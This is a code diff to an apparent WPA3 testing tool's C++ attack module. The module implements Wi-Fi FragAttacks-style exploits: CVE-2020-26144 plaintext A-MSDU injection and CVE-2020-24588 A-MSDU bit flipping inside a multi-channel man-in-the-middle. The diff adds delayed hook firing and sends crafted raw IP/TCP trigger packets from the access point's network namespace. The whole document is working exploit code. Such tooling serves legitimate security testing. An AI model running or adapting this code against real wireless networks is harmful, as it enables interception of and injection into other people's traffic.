@@ -1,21 +1,20 @@
 #include "attacks/mc_mitm/amsdu/amsdu.h"
-
 #include <arpa/inet.h>
 #include <cerrno>
 #include <cstring>
+#include <fcntl.h>
 #include <netinet/in.h>
+#include <sched.h>
 #include <sys/socket.h>
+#include <sys/wait.h>
 #include <tins/tins.h>
-
+#include <unistd.h>
 #include "attacks/mc_mitm/mc_mitm_hooks.h"
 #include "attacks/mc_mitm/wifi_util.h"
 #include "logger/log.h"
-
 namespace wpa3_tester::amsdu {
 using namespace std;
 using namespace Tins;
-
-
 // Hooks: fire CVE-2020-26144 injection once the MitM is live
 namespace {
 class AmsduHooks : public McMitmHooks {
@@ -23,10 +22,28 @@ class AmsduHooks : public McMitmHooks {
 public:
     explicit AmsduHooks(AmsduAttack *a) : attack_(a) {}
     void on_client_connected(McMitm &) override {
-        attack_->inject_amsdu_26144();
-        attack_->send_trigger_24588();
+        attack_->schedule_hooks();
     }
 };
+}
+void AmsduAttack::schedule_hooks() {
+    if(hook_delay_ms <= 0) {
+        fire_hooks();
+        return;
+    }
+    hooks_deadline_ = std::chrono::steady_clock::now() + std::chrono::milliseconds(hook_delay_ms);
+    hooks_pending_ = true;
+    log(LogLevel::INFO, "A-MSDU hooks scheduled in {} ms", hook_delay_ms);
+}
+void AmsduAttack::process_pending_hooks() {
+    if(!hooks_pending_) return;
+    if(std::chrono::steady_clock::now() < hooks_deadline_) return;
+    hooks_pending_ = false;
+    fire_hooks();
+}
+void AmsduAttack::fire_hooks() {
+    inject_amsdu_26144();
+    send_trigger_24588();
 }
 void AmsduAttack::run(RunStatus &rs, int timeout_sec) {
     if(!victim_ip.empty() && watch_inner_size == 0)
@@ -59,6 +76,7 @@ void AmsduAttack::flip_amsdu_bit(frame_raw_t &raw) {
     raw[qos_off] |= 0x80;  // A-MSDU Present = bit 7 of QoS Control byte 0
 }
 void AmsduAttack::handle_rx_real_chan(const unique_ptr<PDU> &pdu, const frame_raw_t &raw) {
+    process_pending_hooks();
     if(is_trigger_frame(raw)) {
         log(LogLevel::INFO, "A-MSDU CVE-2020-24588: trigger frame (inner={}B), flipping A-MSDU bit", watch_inner_size);
         frame_raw_t modified = raw;
@@ -68,6 +86,10 @@ void AmsduAttack::handle_rx_real_chan(const unique_ptr<PDU> &pdu, const frame_ra
         return;
     }
     McMitm::handle_rx_real_chan(pdu, raw);
+}
+void AmsduAttack::handle_rx_rogue_chan(const unique_ptr<PDU> &pdu, const frame_raw_t &raw) {
+    process_pending_hooks();
+    McMitm::handle_rx_rogue_chan(pdu, raw);
 }
 // CVE-2020-26144 - plaintext EAPOL-looking A-MSDU injection
 // A-MSDU subframe:  dst(6) + src(6) + len(2) + data + padding
@@ -191,7 +213,7 @@ uint16_t AmsduAttack::ip_checksum(const uint8_t *buf, const size_t len) {
     while(sum >> 16) sum = (sum & 0xFFFF) + (sum >> 16);
     return ~static_cast<uint16_t>(sum);
 }
-size_t AmsduAttack::compute_watch_inner_size() {
+size_t AmsduAttack::compute_watch_inner_size() const {
     const auto payload = build_amsdu_payload();
     // sf1 = dst(6)+src(6)+len(2)+data(4) = 18 B, padded to 20 (18%4==2, not last)
     const size_t sf2_size = payload.size() - 20;
@@ -212,7 +234,17 @@ void AmsduAttack::send_trigger_24588() {
     }
     // dst.sin_addr.s_addr is in network byte order (big-endian)
     const uint8_t *dst_b = reinterpret_cast<const uint8_t *>(&dst.sin_addr.s_addr);
-    constexpr uint8_t src_b[4] = {10, 0, 0, 1};  // attacker source IP
+    // Trigger must originate on the AP's side of the link, otherwise it never
+    // traverses the real AP (root netns has no route to the client subnet).
+    const std::string src_ip = ap[SK::ip_addr].value_or("172.16.100.1");
+    uint8_t src_b[4] = {172, 16, 100, 1};
+    {
+        struct in_addr sa{};
+        if(inet_pton(AF_INET, src_ip.c_str(), &sa) == 1)
+            memcpy(src_b, reinterpret_cast<const uint8_t *>(&sa.s_addr), 4);
+        else
+            log(LogLevel::WARNING, "A-MSDU CVE-2020-24588: invalid AP ip_addr '{}', using 172.16.100.1", src_ip);
+    }
     const uint16_t total_len = static_cast<uint16_t>(40 + sf2.size());  // IP(20)+TCP(20)+sf2
     vector<uint8_t> pkt;
     pkt.reserve(total_len);
@@ -253,16 +285,43 @@ void AmsduAttack::send_trigger_24588() {
     const uint16_t tcp_cs = ip_checksum(pseudo.data(), pseudo.size());
     pkt[tcp_off + 16] = tcp_cs >> 8;
     pkt[tcp_off + 17] = tcp_cs & 0xFF;
-    const int fd = socket(AF_INET, SOCK_RAW, IPPROTO_RAW);
-    if(fd < 0) {
-        log(LogLevel::ERROR, "A-MSDU CVE-2020-24588: raw socket failed: {}", strerror(errno));
+    // Send from inside the AP's network namespace so the packet is routed
+    // through the real AP and encrypted towards the victim.
+    const std::string ap_netns = ap[SK::netns].value_or("");
+    int nfd = -1;
+    if(!ap_netns.empty()) {
+        nfd = open(("/var/run/netns/" + ap_netns).c_str(), O_RDONLY | O_CLOEXEC);
+        if(nfd < 0)
+            log(LogLevel::ERROR, "A-MSDU CVE-2020-24588: cannot open netns '{}': {}", ap_netns, strerror(errno));
+    }
+    const pid_t pid = fork();
+    if(pid == 0) {
+        if(nfd >= 0 && setns(nfd, CLONE_NEWNET) != 0) _exit(10);
+        const int fd = socket(AF_INET, SOCK_RAW, IPPROTO_RAW);
+        if(fd < 0) _exit(11);
+        constexpr int on = 1;
+        setsockopt(fd, IPPROTO_IP, IP_HDRINCL, &on, sizeof(on));
+        int sent = 0;
+        for(int i = 0; i < trigger_count; ++i) {
+            if(sendto(fd, pkt.data(), pkt.size(), 0,
+                   reinterpret_cast<const sockaddr *>(&dst), sizeof(dst)) >= 0)
+                sent++;
+        }
+        close(fd);
+        _exit(sent == trigger_count ? 0 : 12);
+    }
+    if(nfd >= 0) close(nfd);
+    if(pid < 0) {
+        log(LogLevel::ERROR, "A-MSDU CVE-2020-24588: fork failed: {}", strerror(errno));
         return;
     }
-	constexpr int on = 1;
-    setsockopt(fd, IPPROTO_IP, IP_HDRINCL, &on, sizeof(on));
-    for(int i = 0; i < trigger_count; ++i)
-        sendto(fd, pkt.data(), pkt.size(), 0,
-               reinterpret_cast<const sockaddr *>(&dst), sizeof(dst));
-    close(fd);
+    int status = 0;
+    waitpid(pid, &status, 0);
+    if(!WIFEXITED(status) || WEXITSTATUS(status) != 0)
+        log(LogLevel::ERROR, "A-MSDU CVE-2020-24588: trigger send failed in netns '{}' (status={})",
+            ap_netns, WIFEXITED(status) ? WEXITSTATUS(status) : -1);
+    else
+        log(LogLevel::INFO, "A-MSDU CVE-2020-24588: sent {} trigger packets src={} netns={}",
+            trigger_count, src_ip, ap_netns.empty() ? "root" : ap_netns);
 }
 }
